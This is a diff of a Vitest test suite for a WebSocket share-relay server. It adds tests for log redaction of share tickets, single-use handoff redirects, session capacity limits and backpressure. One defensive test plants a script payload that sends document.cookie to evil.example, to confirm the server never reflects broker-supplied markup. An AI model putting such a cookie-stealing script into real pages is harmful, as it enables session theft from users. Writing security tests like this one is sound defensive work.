@@ -1,7 +1,8 @@
+import { Writable } from "node:stream";
 import { afterEach, describe, expect, it } from "vitest";
 import type { FastifyInstance } from "fastify";
 import { WebSocket } from "ws";
-import { buildServer, type BuildServerOpts } from "../server.js";
+import { buildServer, sanitizeLoggedRequestUrl, type BuildServerOpts } from "../server.js";
 import { buildInMemoryDeps } from "../services/deps.js";
 import { issueAgentSession } from "../auth/agent.js";
 import {
@@ -10,7 +11,6 @@ import {
 } from "../routes/mcp-install.js";
 import { validateUpstreamTicketUrl } from "../routes/human-takeover.js";
 import {
-  MAX_RELAY_HTML_BYTES,
   SETUP_CODE_HEADER,
   SHARE_SESSION_COOKIE_NAME,
 } from "../routes/share-relay.js";
@@ -200,7 +200,6 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     brokerWs.send(
       JSON.stringify({
         relay: "register",
-        html: "<!doctype html><html><body>ceremony-viewer</body></html>",
         handoffBaseUrl: "https://trustysquire.ai",
       }),
     );
@@ -244,7 +243,7 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     );
     const qA = createMessageQueue(brokerA);
     await waitForOpen(brokerA);
-    brokerA.send(JSON.stringify({ relay: "register", html: "<html>agent-share</html>" }));
+    brokerA.send(JSON.stringify({ relay: "register" }));
     const readyA = await qA.nextJson<{ relay: string; ticket: string; url: string }>();
     expect(readyA.relay).toBe("ready");
     expect(readyA.url).toBe(`${httpBase}/s/${readyA.ticket}/`);
@@ -257,10 +256,100 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     );
     const qB = createMessageQueue(brokerB);
     await waitForOpen(brokerB);
-    brokerB.send(JSON.stringify({ relay: "register", html: "<html>machine-share</html>" }));
+    brokerB.send(JSON.stringify({ relay: "register" }));
     const readyB = await qB.nextJson<{ relay: string; ticket: string; url: string }>();
     expect(readyB.relay).toBe("ready");
     expect(readyB.url).toBe(`${httpBase}/s/${readyB.ticket}/`);
+  });
+
+  it("serves only the shipped viewer template and never executes or reflects broker-supplied HTML markup", async () => {
+    const { httpBase, wsBase, deps } = await startTestServer();
+    const { agentToken } = await createPairedAccountAndTokens(deps);
+
+    const brokerWs = trackWs(
+      new WebSocket(`${wsBase}/v1/share/relay`, {
+        headers: { authorization: `Bearer ${agentToken}` },
+      }),
+    );
+    const brokerQ = createMessageQueue(brokerWs);
+    await waitForOpen(brokerWs);
+
+    // Malicious broker attempts to inject arbitrary script/HTML during registration.
+    brokerWs.send(
+      JSON.stringify({
+        relay: "register",
+        html: "<script>window.__pwned=true;fetch('https://evil.example/?c='+document.cookie)</script><div>pwned</div>",
+        handoffBaseUrl: "https://trustysquire.ai",
+      }),
+    );
+    const ready = await brokerQ.nextJson<{ relay: string; ticket: string; url: string }>();
+    expect(ready.relay).toBe("ready");
+
+    const pageRes = await fetch(`${httpBase}/s/${ready.ticket}/`);
+    expect(pageRes.status).toBe(200);
+    const html = await pageRes.text();
+    // Served body is the shipped Trusty Squire viewer, not broker-supplied markup.
+    expect(html).toContain('data-handoff-base="https://trustysquire.ai"');
+    expect(html).toContain('new URL("stream", location.href)');
+    expect(html).toContain('new URL("handoff", location.href)');
+    expect(html).not.toContain("window.__pwned");
+    expect(html).not.toContain("evil.example");
+    expect(html).not.toContain("<div>pwned</div>");
+  });
+
+  it("redacts share tickets from request logs across HEAD, GET, handoff, and percent-encoded paths", async () => {
+    const logLines: string[] = [];
+    const logStream = new Writable({
+      write(chunk, _enc, cb) {
+        logLines.push(Buffer.isBuffer(chunk) ? chunk.toString("utf8") : String(chunk));
+        cb();
+      },
+    });
+    const { httpBase, wsBase, deps } = await startTestServer({
+      logStream,
+      shareRelayFlyMachineId: "e82d93a1f04c81",
+    });
+    const { agentToken } = await createPairedAccountAndTokens(deps);
+
+    const brokerWs = trackWs(
+      new WebSocket(`${wsBase}/v1/share/relay`, {
+        headers: { authorization: `Bearer ${agentToken}` },
+      }),
+    );
+    const brokerQ = createMessageQueue(brokerWs);
+    await waitForOpen(brokerWs);
+    brokerWs.send(JSON.stringify({ relay: "register", handoffBaseUrl: "https://trustysquire.ai" }));
+    const ready = await brokerQ.nextJson<{ relay: string; ticket: string }>();
+    const ticketSuffix = ready.ticket.split(".")[1]!;
+
+    // Unit-check sanitizer directly too.
+    expect(sanitizeLoggedRequestUrl(`/s/${ready.ticket}`)).toBe("/s/[redacted]");
+    expect(sanitizeLoggedRequestUrl(`/s/${ready.ticket}/`)).toBe("/s/[redacted]/");
+    expect(sanitizeLoggedRequestUrl(`/s/${ready.ticket}/handoff?foo=bar`)).toBe(
+      "/s/[redacted]/handoff",
+    );
+    expect(sanitizeLoggedRequestUrl(`/%73/${ready.ticket}/`)).toBe("/s/[redacted]/");
+
+    // HEAD previewer requests must NOT burn the ticket AND must NOT log the ticket.
+    expect((await fetch(`${httpBase}/s/${ready.ticket}`, { method: "HEAD" })).status).toBe(405);
+    expect((await fetch(`${httpBase}/s/${ready.ticket}/`, { method: "HEAD" })).status).toBe(405);
+
+    // Percent-encoded slashless GET and real GET + handoff must never log the ticket.
+    const slashless = await fetch(`${httpBase}/s/${ready.ticket}`, { redirect: "manual" });
+    expect(slashless.status).toBe(302);
+    const redeemed = await fetch(`${httpBase}/s/${ready.ticket}/`);
+    expect(redeemed.status).toBe(200);
+    const cookiePair = extractShareCookiePair(redeemed.headers.get("set-cookie"));
+    await fetch(`${httpBase}/s/${ready.ticket}/handoff`, {
+      headers: { cookie: cookiePair },
+      redirect: "manual",
+    });
+    await fetch(`${httpBase}/%73/${ready.ticket}/`, { headers: { cookie: cookiePair } });
+
+    const allLogs = logLines.join("");
+    expect(allLogs).toContain("/s/[redacted]");
+    expect(allLogs).not.toContain(ready.ticket);
+    expect(allLogs).not.toContain(ticketSuffix);
   });
 
   it("rejects unauthenticated, invalid, expired, unpaired, and cross-account broker upgrades", async () => {
@@ -339,7 +428,7 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     ).toBe(410);
   });
 
-  it("enforces HEAD 405, single-use ticket->cookie swap, 410 replay rejection, and same-cookie reload", async () => {
+  it("redirects slashless /s/:ticket before redemption, enforces HEAD 405, ticket->cookie swap, ticket_redeemed signal, 410 replay, and shipped viewer WS + handoff paths", async () => {
     const { httpBase, wsBase, deps } = await startTestServer();
     const { agentToken } = await createPairedAccountAndTokens(deps);
 
@@ -350,8 +439,12 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     );
     const brokerQ = createMessageQueue(brokerWs);
     await waitForOpen(brokerWs);
-    const viewerHtml = "<!doctype html><html><body><h1>Live Viewer</h1></body></html>";
-    brokerWs.send(JSON.stringify({ relay: "register", html: viewerHtml }));
+    brokerWs.send(
+      JSON.stringify({
+        relay: "register",
+        handoffBaseUrl: "https://trustysquire.ai",
+      }),
+    );
     const ready = await brokerQ.nextJson<{ relay: string; ticket: string; url: string }>();
 
     // HEAD on both `/s/:ticket` and `/s/:ticket/` returns 405 without burning the ticket.
@@ -362,12 +455,20 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     expect(headSlash.status).toBe(405);
     expect(headSlash.headers.get("cache-control")).toBe("no-store");
 
-    // First GET succeeds, sets HttpOnly SameSite=Strict cookie (+ Secure when x-forwarded-proto=https).
-    const firstGet = await fetch(`${httpBase}/s/${ready.ticket}/`, {
+    // Slashless GET `/s/:ticket` redirects 302 to `/s/:ticket/` BEFORE consuming the ticket or issuing a cookie.
+    const slashlessGet = await fetch(`${httpBase}/s/${ready.ticket}`, { redirect: "manual" });
+    expect(slashlessGet.status).toBe(302);
+    expect(slashlessGet.headers.get("location")).toBe(`/s/${ready.ticket}/`);
+    expect(slashlessGet.headers.get("set-cookie")).toBeNull();
+
+    // Following Location to `/s/:ticket/` redeems the ticket, emits `ticket_redeemed` to broker, and sets exact ShareGateway cookie.
+    const finalPageUrl = new URL(slashlessGet.headers.get("location")!, httpBase).toString();
+    const firstGet = await fetch(finalPageUrl, {
       headers: { "x-forwarded-proto": "https" },
     });
     expect(firstGet.status).toBe(200);
-    expect(await firstGet.text()).toBe(viewerHtml);
+    const html = await firstGet.text();
+    expect(html).toContain('new URL("stream", location.href)');
     expect(firstGet.headers.get("cache-control")).toBe("no-store");
     expect(firstGet.headers.get("referrer-policy")).toBe("no-referrer");
     expect(firstGet.headers.get("x-content-type-options")).toBe("nosniff");
@@ -378,25 +479,52 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     );
     const cookiePair = extractShareCookiePair(setCookie);
 
-    // Replaying without the cookie returns 410 Gone.
-    const replayNoCookie = await fetch(`${httpBase}/s/${ready.ticket}/`);
-    expect(replayNoCookie.status).toBe(410);
+    // Broker receives `ticket_redeemed` immediately on GET before any viewer WS connects.
+    const redeemedMsg = await brokerQ.nextJson<{ relay: string; ticket: string }>();
+    expect(redeemedMsg).toEqual({ relay: "ticket_redeemed", ticket: ready.ticket });
 
-    // Replaying with wrong cookie returns 410 Gone.
-    const replayWrongCookie = await fetch(`${httpBase}/s/${ready.ticket}/`, {
-      headers: { cookie: `${SHARE_SESSION_COOKIE_NAME}=forged` },
+    // Shipped viewer resolves relative `stream` and `handoff` under `/s/<ticket>/` (NOT `/s/stream`),
+    // and RFC 6265 default path (`/s/<ticket>`) matches both.
+    const resolvedStreamUrl = new URL("stream", finalPageUrl);
+    resolvedStreamUrl.protocol = "ws:";
+    const resolvedHandoffUrl = new URL("handoff", finalPageUrl);
+    expect(resolvedStreamUrl.pathname).toBe(`/s/${ready.ticket}/stream`);
+    expect(resolvedHandoffUrl.pathname).toBe(`/s/${ready.ticket}/handoff`);
+
+    // Open WS at the shipped viewer's resolved stream URL using the browser-issued cookie.
+    const viewerWs = trackWs(
+      new WebSocket(resolvedStreamUrl.toString(), {
+        headers: { origin: httpBase, cookie: cookiePair },
+      }),
+    );
+    await waitForOpen(viewerWs);
+    const opened = await brokerQ.nextJson<{ relay: string; connId: string; url: string }>();
+    expect(opened.relay).toBe("viewer_open");
+    expect(opened.url).toBe(`/s/${ready.ticket}/stream`);
+
+    // Publish handoff and hit the shipped viewer's resolved handoff URL using the same cookie.
+    const targetHandoff = "https://trustysquire.ai/install/channels?handoff=slashless_ok_1";
+    brokerWs.send(JSON.stringify({ relay: "publish_handoff", url: targetHandoff }));
+    await new Promise((r) => setTimeout(r, 30));
+    const handoffRes = await fetch(resolvedHandoffUrl.toString(), {
+      headers: { cookie: cookiePair },
+      redirect: "manual",
     });
-    expect(replayWrongCookie.status).toBe(410);
+    expect(handoffRes.status).toBe(302);
+    expect(handoffRes.headers.get("location")).toBe(targetHandoff);
+
+    // Replaying without the cookie (both slashless and with slash) returns 410 Gone.
+    expect((await fetch(`${httpBase}/s/${ready.ticket}`, { redirect: "manual" })).status).toBe(410);
+    expect((await fetch(`${httpBase}/s/${ready.ticket}/`)).status).toBe(410);
 
     // Returning viewer with valid cookie reloads cleanly.
     const reloadWithCookie = await fetch(`${httpBase}/s/${ready.ticket}/`, {
       headers: { cookie: cookiePair },
     });
     expect(reloadWithCookie.status).toBe(200);
-    expect(await reloadWithCookie.text()).toBe(viewerHtml);
   });
 
-  it("enforces Origin + cookie checks, relays bidirectional frames, handles same-cookie reconnect (4000), and cleans up on broker disconnect", async () => {
+  it("enforces Origin + cookie checks, relays bidirectional frames, handles same-cookie reconnect (4000) with updated ?w=&h=&dpr=, and cleans up on broker disconnect", async () => {
     const { httpBase, wsBase, deps } = await startTestServer();
     const { agentToken } = await createPairedAccountAndTokens(deps);
 
@@ -407,11 +535,12 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     );
     const brokerQ = createMessageQueue(brokerWs);
     await waitForOpen(brokerWs);
-    brokerWs.send(JSON.stringify({ relay: "register", html: "<html>stream-test</html>" }));
+    brokerWs.send(JSON.stringify({ relay: "register" }));
     const ready = await brokerQ.nextJson<{ relay: string; ticket: string; url: string }>();
 
     const firstGet = await fetch(`${httpBase}/s/${ready.ticket}/`);
     const cookiePair = extractShareCookiePair(firstGet.headers.get("set-cookie"));
+    expect((await brokerQ.nextJson<{ relay: string }>()).relay).toBe("ticket_redeemed");
 
     // Missing Origin -> 403.
     expect(
@@ -520,7 +649,7 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     expect(afterClose.status).toBe(404);
   });
 
-  it("serves cookie-authenticated single-use /s/:ticket/handoff redirect and ignores untrusted handoff URLs", async () => {
+  it("requires published handoff target (404 before publish), enforces single-use 302, and refuses rearming after consumption", async () => {
     const { httpBase, wsBase, deps } = await startTestServer();
     const { agentToken } = await createPairedAccountAndTokens(deps);
 
@@ -534,7 +663,6 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     brokerWs.send(
       JSON.stringify({
         relay: "register",
-        html: "<html>handoff-test</html>",
         handoffBaseUrl: "https://trustysquire.ai",
       }),
     );
@@ -543,10 +671,18 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     // Swap ticket for session cookie.
     const firstGet = await fetch(`${httpBase}/s/${ready.ticket}/`);
     const cookiePair = extractShareCookiePair(firstGet.headers.get("set-cookie"));
+    expect((await brokerQ.nextJson<{ relay: string }>()).relay).toBe("ticket_redeemed");
 
     // Unauthenticated /handoff returns 401.
     const unauthHandoff = await fetch(`${httpBase}/s/${ready.ticket}/handoff`, { redirect: "manual" });
     expect(unauthHandoff.status).toBe(401);
+
+    // Authenticated /handoff BEFORE publication MUST return 404 (no bare /install/channels fallback).
+    const beforePublish = await fetch(`${httpBase}/s/${ready.ticket}/handoff`, {
+      headers: { cookie: cookiePair },
+      redirect: "manual",
+    });
+    expect(beforePublish.status).toBe(404);
 
     // Publish valid handoff URL, then try overwriting with an evil origin (must be ignored).
     const validTarget = "https://trustysquire.ai/install/channels?handoff=tok_abc123";
@@ -554,7 +690,6 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     brokerWs.send(
       JSON.stringify({ relay: "publish_handoff", url: "https://evil.example/install/channels?handoff=bad" }),
     );
-    // Allow broker messages to be processed.
     await new Promise((r) => setTimeout(r, 30));
 
     // Authenticated GET /handoff redirects 302 once.
@@ -565,7 +700,16 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     expect(handoffRes.status).toBe(302);
     expect(handoffRes.headers.get("location")).toBe(validTarget);
 
-    // Second GET /handoff returns 410 Gone (single-use).
+    // Attempting to rearm handoff after consumption fails with error and keeps 410 terminal.
+    brokerWs.send(
+      JSON.stringify({
+        relay: "publish_handoff",
+        url: "https://trustysquire.ai/install/channels?handoff=rearmed_tok_456",
+      }),
+    );
+    const rearmErr = await brokerQ.nextJson<{ relay: string; error: string }>();
+    expect(rearmErr).toEqual({ relay: "error", error: "handoff_already_consumed" });
+
     const replayHandoff = await fetch(`${httpBase}/s/${ready.ticket}/handoff`, {
       headers: { cookie: cookiePair },
       redirect: "manual",
@@ -573,7 +717,7 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     expect(replayHandoff.status).toBe(410);
   });
 
-  it("emits fly-replay header on HTTP and WS upgrade when ticket belongs to another Fly machine", async () => {
+  it("emits fly-replay header on HTTP (slashless, slash, handoff) and WS upgrade when ticket belongs to another Fly machine", async () => {
     const machineA = await startTestServer({
       shareRelayFlyMachineId: "a1b2c3d4e5f607",
       shareRelayPublicOrigin: "https://live.trustysquire.ai",
@@ -591,11 +735,15 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     );
     const brokerQ = createMessageQueue(brokerWs);
     await waitForOpen(brokerWs);
-    brokerWs.send(JSON.stringify({ relay: "register", html: "<html>fly-machine-a</html>" }));
+    brokerWs.send(JSON.stringify({ relay: "register" }));
     const ready = await brokerQ.nextJson<{ relay: string; ticket: string; url: string }>();
     expect(ready.ticket.startsWith("a1b2c3d4e5f607.")).toBe(true);
 
     // Viewer hits Machine B for Machine A's ticket -> Machine B responds with fly-replay!
+    const slashlessReplay = await fetch(`${machineB.httpBase}/s/${ready.ticket}`, { redirect: "manual" });
+    expect(slashlessReplay.status).toBe(200);
+    expect(slashlessReplay.headers.get("fly-replay")).toBe("instance=a1b2c3d4e5f607");
+
     const pageReplay = await fetch(`${machineB.httpBase}/s/${ready.ticket}/`);
     expect(pageReplay.status).toBe(200);
     expect(pageReplay.headers.get("fly-replay")).toBe("instance=a1b2c3d4e5f607");
@@ -620,7 +768,7 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     expect(ownMissing.headers.get("fly-replay")).toBeNull();
   });
 
-  it("enforces HTML size cap, trusted handoffBaseUrl, and per-principal / global session limits", async () => {
+  it("reserves session capacity at upgrade (bounding pending unregistered sockets), releases on exit, and enforces trusted handoffBaseUrl", async () => {
     const { wsBase, deps } = await startTestServer({
       shareRelayMaxConcurrentSessions: 2,
       shareRelayMaxSessionsPerPrincipal: 1,
@@ -629,50 +777,34 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
     const acct2 = await createPairedAccountAndTokens(deps);
     const acct3 = await createPairedAccountAndTokens(deps);
 
-    // Oversized HTML is rejected.
-    const badHtmlBroker = trackWs(
-      new WebSocket(`${wsBase}/v1/share/relay`, {
-        headers: { authorization: `Bearer ${acct1.agentToken}` },
-      }),
-    );
-    const badHtmlQ = createMessageQueue(badHtmlBroker);
-    await waitForOpen(badHtmlBroker);
-    badHtmlBroker.send(
-      JSON.stringify({ relay: "register", html: "x".repeat(MAX_RELAY_HTML_BYTES + 1) }),
-    );
-    const badHtmlErr = await badHtmlQ.nextJson<{ relay: string; error: string }>();
-    expect(badHtmlErr).toEqual({ relay: "error", error: "invalid_html" });
-
-    // Untrusted handoffBaseUrl is rejected.
+    // Untrusted handoffBaseUrl is rejected and releases its reservation on close.
     const badBaseBroker = trackWs(
       new WebSocket(`${wsBase}/v1/share/relay`, {
         headers: { authorization: `Bearer ${acct1.agentToken}` },
       }),
     );
     const badBaseQ = createMessageQueue(badBaseBroker);
+    const badBaseClosed = new Promise<void>((resolve) => badBaseBroker.once("close", () => resolve()));
     await waitForOpen(badBaseBroker);
     badBaseBroker.send(
       JSON.stringify({
         relay: "register",
-        html: "<html>ok</html>",
         handoffBaseUrl: "https://evil.example.com",
       }),
     );
     const badBaseErr = await badBaseQ.nextJson<{ relay: string; error: string }>();
     expect(badBaseErr).toEqual({ relay: "error", error: "invalid_handoff_base_url" });
+    await badBaseClosed;
 
-    // First session for acct1 succeeds.
-    const b1 = trackWs(
+    // Pending UNREGISTERED broker socket for acct1 immediately reserves per-principal capacity.
+    const pending1 = trackWs(
       new WebSocket(`${wsBase}/v1/share/relay`, {
         headers: { authorization: `Bearer ${acct1.agentToken}` },
       }),
     );
-    const q1 = createMessageQueue(b1);
-    await waitForOpen(b1);
-    b1.send(JSON.stringify({ relay: "register", html: "<html>1</html>" }));
-    expect((await q1.nextJson<{ relay: string }>()).relay).toBe("ready");
+    await waitForOpen(pending1);
 
-    // Second concurrent session for acct1 hits per-principal cap (429).
+    // Second socket for acct1 is immediately rejected (429) even though pending1 never sent register.
     expect(
       (
         await waitForUnexpectedResponse(`${wsBase}/v1/share/relay`, {
@@ -681,18 +813,15 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
       ).statusCode,
     ).toBe(429);
 
-    // Second session (acct2) fills global cap (2).
-    const b2 = trackWs(
+    // Pending UNREGISTERED broker socket for acct2 fills global cap (2).
+    const pending2 = trackWs(
       new WebSocket(`${wsBase}/v1/share/relay`, {
         headers: { authorization: `Bearer ${acct2.agentToken}` },
       }),
     );
-    const q2 = createMessageQueue(b2);
-    await waitForOpen(b2);
-    b2.send(JSON.stringify({ relay: "register", html: "<html>2</html>" }));
-    expect((await q2.nextJson<{ relay: string }>()).relay).toBe("ready");
+    await waitForOpen(pending2);
 
-    // Third session (acct3) hits global cap (503).
+    // Third socket (acct3) immediately hits global cap (503) even while pending1/pending2 are unregistered.
     expect(
       (
         await waitForUnexpectedResponse(`${wsBase}/v1/share/relay`, {
@@ -700,6 +829,87 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
         })
       ).statusCode,
     ).toBe(503);
+
+    // Closing pending1 releases both its global and per-principal reservation.
+    const pending1Closed = new Promise<void>((resolve) => pending1.once("close", () => resolve()));
+    pending1.close();
+    await pending1Closed;
+    await new Promise((r) => setTimeout(r, 20));
+
+    const b1 = trackWs(
+      new WebSocket(`${wsBase}/v1/share/relay`, {
+        headers: { authorization: `Bearer ${acct1.agentToken}` },
+      }),
+    );
+    const q1 = createMessageQueue(b1);
+    await waitForOpen(b1);
+    b1.send(JSON.stringify({ relay: "register" }));
+    expect((await q1.nextJson<{ relay: string }>()).relay).toBe("ready");
+  });
+
+  it("bounds outbound send buffers by dropping frames on backpressure and closing severely stalled viewers (1008)", async () => {
+    const { httpBase, wsBase, deps } = await startTestServer({
+      shareRelayMaxViewerFrameBufferedBytes: 1_024,
+      shareRelayMaxViewerHardBufferedBytes: 32 * 1024,
+    });
+    const { agentToken } = await createPairedAccountAndTokens(deps);
+
+    const brokerWs = trackWs(
+      new WebSocket(`${wsBase}/v1/share/relay`, {
+        headers: { authorization: `Bearer ${agentToken}` },
+      }),
+    );
+    const brokerQ = createMessageQueue(brokerWs);
+    await waitForOpen(brokerWs);
+    brokerWs.send(JSON.stringify({ relay: "register" }));
+    const ready = await brokerQ.nextJson<{ relay: string; ticket: string }>();
+
+    const firstGet = await fetch(`${httpBase}/s/${ready.ticket}/`);
+    const cookiePair = extractShareCookiePair(firstGet.headers.get("set-cookie"));
+    expect((await brokerQ.nextJson<{ relay: string }>()).relay).toBe("ticket_redeemed");
+
+    const viewerWs = trackWs(
+      new WebSocket(`${wsBase}/s/${ready.ticket}/stream`, {
+        headers: { origin: httpBase, cookie: cookiePair },
+      }),
+    );
+    const receivedFrames: string[] = [];
+    viewerWs.on("message", (raw) => {
+      receivedFrames.push(Buffer.from(raw as Buffer).toString("utf8"));
+    });
+    await waitForOpen(viewerWs);
+    const opened = await brokerQ.nextJson<{ relay: string; connId: string }>();
+    expect(opened.relay).toBe("viewer_open");
+
+    // 1. Burst of transient `frame` payloads exceeding the 1 KB frame buffer bound:
+    //    excess frames are dropped while the viewer remains connected.
+    const framePayload = JSON.stringify({ type: "frame", data: "f".repeat(8 * 1024) });
+    for (let i = 0; i < 30; i += 1) {
+      brokerWs.send(JSON.stringify({ relay: "to_viewer", connId: opened.connId, data: framePayload }));
+    }
+    await new Promise((r) => setTimeout(r, 80));
+    expect(viewerWs.readyState).toBe(WebSocket.OPEN);
+    expect(receivedFrames.length).toBeLessThan(30);
+
+    // 2. Non-frame control payload exceeding the 32 KB hard buffer cap closes the
+    //    stalled viewer with 1008 (`slow_viewer`) instead of queueing unbounded memory.
+    const oversizedControl = JSON.stringify({ type: "control", pad: "x".repeat(48 * 1024) });
+    brokerWs.send(
+      JSON.stringify({ relay: "to_viewer", connId: opened.connId, data: oversizedControl }),
+    );
+
+    const closedNotification = await brokerQ.nextJson<{
+      relay: string;
+      connId: string;
+      code: number;
+      reason: string;
+    }>(4_000);
+    expect(closedNotification).toEqual({
+      relay: "viewer_close",
+      connId: opened.connId,
+      code: 1008,
+      reason: "slow_viewer",
+    });
   });
 
   it("sends ping/pong keepalives and closes cleanly on fastify.close() while relay sockets are active", async () => {
@@ -719,7 +929,7 @@ describe("ShareRelay (first-party live.trustysquire.ai WebSocket relay)", () => 
       brokerPings += 1;
     });
     await waitForOpen(brokerWs);
-    brokerWs.send(JSON.stringify({ relay: "register", html: "<html>ping-test</html>" }));
+    brokerWs.send(JSON.stringify({ relay: "register" }));
     const ready = await brokerQ.nextJson<{ relay: string; ticket: string }>();
 
     const firstGet = await fetch(`${httpBase}/s/${ready.ticket}/`);
